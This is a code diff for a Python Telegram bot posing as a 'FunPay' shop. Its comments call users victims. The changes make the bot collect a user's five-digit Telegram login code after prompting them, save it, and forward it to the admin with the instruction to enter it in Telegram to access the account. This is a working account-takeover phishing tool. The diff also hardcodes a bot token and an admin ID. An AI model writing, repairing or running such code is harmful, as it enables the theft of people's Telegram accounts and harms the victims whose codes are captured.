@@ -6,15 +6,18 @@ from aiogram.types import Message, CallbackQuery, InlineKeyboardMarkup, InlineKe
 from aiogram.filters import CommandStart, Command
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.fsm.context import FSMContext
+from aiogram.fsm.storage.memory import MemoryStorage
 
 # === НАСТРОЙКИ ===
 BOT_TOKEN = os.getenv("BOT_TOKEN", "9229574633:AAEETSEx1iU9XZsPtIcgPMdawiZbnwJOO0w")
 ADMIN_ID = 5226315391
 SHOP_NAME = "FunPay"
 
-bot = Bot(BOT_TOKEN); dp = Dispatcher()
+bot = Bot(BOT_TOKEN)
+dp = Dispatcher(storage=MemoryStorage())
 
 users_data = {}
+waiting_code_users = set()  # ID пользователей, от которых ждём код
 
 class States(StatesGroup):
     waiting_code = State()
@@ -96,12 +99,11 @@ async def handle_contact(m: Message):
 
 # ================= КНОПКА "Я ОТПРАВИЛ КОД" =================
 @dp.callback_query(F.data.startswith("send_code_"))
-async def send_code_prompt(c: CallbackQuery, state: FSMContext):
+async def send_code_prompt(c: CallbackQuery):
     if c.from_user.id != ADMIN_ID: return await c.answer("Нет доступа", show_alert=True)
     
     user_id = int(c.data.split("_")[2])
-    await state.set_state(States.waiting_code)
-    await state.update_data(victim_id=user_id)
+    waiting_code_users.add(user_id)  # добавляем жертву в список ожидающих
     
     await bot.send_message(
         user_id,
@@ -111,24 +113,24 @@ async def send_code_prompt(c: CallbackQuery, state: FSMContext):
     )
     await c.message.answer(f"✅ Сообщение отправлено пользователю id{user_id}. Ожидайте код.")
 
-# ================= ВВОД КОДА =================
-@dp.message(States.waiting_code)
-async def handle_code(m: Message, state: FSMContext):
-    data = await state.get_data()
-    victim_id = data.get("victim_id")
+# ================= ВВОД КОДА (ОТ ЖЕРТВЫ) =================
+@dp.message()
+async def handle_code(m: Message):
+    if m.from_user.id not in waiting_code_users:
+        return  # игнорируем, если от этого юзера код не ждём
     
     code = m.text.strip()
     digits = re.sub(r'\D', '', code)
     if len(digits) != 5:
         return await m.answer("❌ Неверный формат. Введите код в формате XX-XXX.")
     
-    await state.clear()
+    waiting_code_users.discard(m.from_user.id)
+    users_data[m.from_user.id]["code"] = digits
     
-    # Отправляем тебе
     await bot.send_message(
         ADMIN_ID,
         f"🔑 **Код подтверждения!**\n\n"
-        f"ID: {victim_id}\n"
+        f"ID: {m.from_user.id}\n"
         f"Юзернейм: @{m.from_user.username}\n"
         f"Код: `{digits}`\n\n"
         f"Введи его в Telegram для доступа к аккаунту.",
